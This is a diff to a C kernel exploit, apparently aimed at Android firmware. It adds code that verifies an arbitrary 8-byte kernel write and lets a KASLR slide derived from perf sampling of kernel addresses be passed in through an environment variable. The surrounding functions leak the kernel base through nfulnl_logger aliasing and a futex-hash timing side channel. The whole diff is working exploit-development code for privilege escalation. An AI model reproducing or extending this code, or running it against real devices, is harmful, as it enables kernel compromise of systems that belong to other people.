@@ -624,6 +624,19 @@ uint64_t slide_read_stext(void) {
 
   uint64_t off = p0_alias_image_offset(SLIDE_NFULNL_LOGGER);
   uint64_t stext = leaked - off;
+  if (leaked == slide_w2_pi) {
+    pr_success("slide WRITE VERIFIED: boot_id == &W2.pi_tree (%016llx) — "
+               "arbitrary 8-byte kernel write proven\n",
+               (unsigned long long)leaked);
+  }
+  if (kaslr_done) {
+    /* slide came from KASLR_SLIDE env (perf-derived): the erase value is
+     * a constant alias by design, so the alias math below is meaningless
+     * for the slide — return the seeded base. */
+    pr_success("slide boot_id marker=%016llx (using env-seeded base)\n",
+               (unsigned long long)leaked);
+    return kaslr_base;
+  }
   pr_success("slide boot_id_leaked_nfulnl_logger pid=%d value=%016llx stext=%016llx\n",
              getpid(), (unsigned long long)leaked, (unsigned long long)stext);
   pr_success("slide boot_id-derived_stext pid=%d value=%016llx\n",
@@ -675,6 +688,27 @@ uint64_t slide_child_leak_stext(void) {
 }
 
 int slide_leak_kernel_base(void) {
+  {
+    /* Perf-derived slide (see tools/perf-slide): simpleperf kernel-space
+     * sampling on this firmware (perf_event_paranoid=-1) yields live
+     * kernel IPs; fingerprinting them against shipped.elf pins the KASLR
+     * slide. Seed it here so text_addr() paints runtime-correct
+     * constants (sched_class etc.) and S1's erase-write becomes a
+     * verifiable marker instead of a slide source. */
+    const char *sv = getenv("KASLR_SLIDE");
+    if (sv && *sv) {
+      unsigned long long slide = strtoull(sv, NULL, 0);
+      if (slide > 0 && (slide & 0x1fffff) == 0) {
+        kaslr_base = KIMAGE_TEXT_BASE + slide;
+        kaslr_slide = slide;
+        kaslr_done = 1;
+        pr_success("slide pre-seeded from env: base=%016llx slide=%016llx\n",
+                   (unsigned long long)kaslr_base, (unsigned long long)slide);
+      } else {
+        pr_warning("KASLR_SLIDE=%s invalid (must be nonzero, 2MB-aligned)\n", sv);
+      }
+    }
+  }
   {
     /* kernelsnitch's futex-hash timing needs warm per-cpu caches; on a
      * fresh boot the leak misses and every attempt lands nowhere
